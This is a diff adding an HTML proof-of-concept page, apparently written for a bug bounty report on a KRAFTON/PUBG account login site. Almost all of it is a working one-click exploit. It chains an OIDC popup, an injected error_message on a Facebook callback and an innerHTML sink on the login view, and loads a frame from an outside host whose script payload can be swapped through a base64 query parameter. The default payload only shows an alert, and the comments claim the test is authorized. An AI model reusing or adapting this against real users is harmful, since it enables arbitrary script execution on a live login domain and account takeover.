@@ -1,0 +1,33 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>One-click delivery, finding 11929</title>
+<!-- Authorized bug bounty test, finding 11929 (PUBG BBP / KRAFTON ID).
+     One click: the sandboxed frame opens /oidc/auth in a popup (opening an OIDC interaction),
+     then sends that popup to /auth/facebook/callback with the payload in error_message,
+     then closes it and sends this tab to /oidcViews/en/oidclogin, which reads the stored
+     message and writes it into #error-msg-from-server with innerHTML.
+     The popup never renders the page behind the 302, because the sandbox has no
+     allow-popups-to-escape-sandbox and the 302 carries Cross-Origin-Opener-Policy.
+     ?b64=<base64 JSON> swaps the payload the Akamai challenge script ends up running.
+     Default is alert(document.domain). -->
+<h3>Authorized security test (finding 11929)</h3>
+<p>One click. Nothing is collected by this page.</p>
+<iframe id=f sandbox="allow-scripts allow-popups" width=420 height=90></iframe>
+<pre id=log></pre>
+<script>
+const q=new URLSearchParams(location.search), D1=+(q.get('d1')||2500), D2=+(q.get('d2')||2500), STAY=q.has('stay');
+const B64=q.get('b64')||'eyJzZWMtY3AtY2hhbGxlbmdlIjoidHJ1ZSIsInByb3ZpZGVyIjoiY3J5cHRvIiwiY2hsZ19kdXJhdGlvbiI6MSwiYnJhbmRpbmdfdXJsX2NvbnRlbnQiOiJhYm91dDpibGFuayIsImNobGdlX2NvbnRlbnRfdXJsIjoiamF2YXNjcmlwdDphbGVydChkb2N1bWVudC5kb21haW4pLy8ifQ==';
+const B='https://accounts.krafton.com';
+const AUTH=B+'/oidc/auth?client_id=cee838e9-4987-411c-8274-89ed8bf81b4d&redirect_uri=https%3A%2F%2Fpubg.com%2Fmain&response_type=code&scope=openid&prompt=login&state=zqm1&code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM&code_challenge_method=S256';
+const MARK='<iframe id="sec-cpt-if" data-hostname="/\\httpbun.com/mix/s=428/b64='+B64+'?x=" src="//tanknight.blog/poc/p/ukhmhnk59q/frame.html"></iframe>';
+const CB=B+'/auth/facebook/callback?error_code=100&error_message='+encodeURIComponent(MARK);
+const L=B+'/oidcViews/en/oidclogin';
+let lines=[]; const add=s=>{lines.push(new Date().toISOString().slice(11,23)+' '+s);log.textContent=lines.join('\n')};
+f.srcdoc=`<button id=b style="font-size:20px">Start</button><script>
+const S=s=>parent.postMessage(s,'*'); let w;
+const st=t=>{let r=t+' closed='+w.closed;try{r+=' href='+w.location.href}catch(e){r+=' href='+e.name}S(r)};
+b.onclick=()=>{w=window.open(${JSON.stringify(AUTH)},'zqw');S('open auth '+(w?'handle':'null'));if(!w)return;
+ setTimeout(()=>{st('before cb');try{w.location=${JSON.stringify(CB)};S('cb set')}catch(e){S('cb err '+e)}},${D1});
+ setTimeout(()=>{st('before go');try{w.close()}catch(e){}st('after close');S('GO')},${D1+D2});
+};<\/script>`;
+onmessage=e=>{ if(e.source!==f.contentWindow) return; add(e.data); if(e.data==='GO'&&!STAY) location.href=L; };
+</script>
